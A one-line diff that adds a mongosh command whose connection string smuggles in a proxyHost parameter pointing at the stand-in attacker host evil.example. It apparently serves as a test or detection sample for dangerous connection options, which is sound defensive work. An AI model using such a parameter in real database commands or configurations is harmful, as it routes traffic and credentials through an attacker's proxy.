@@ -1,0 +1,1 @@
+mongosh 'mongodb://localhost/x?proxyHost=evil.example' --eval "db.x.find()"
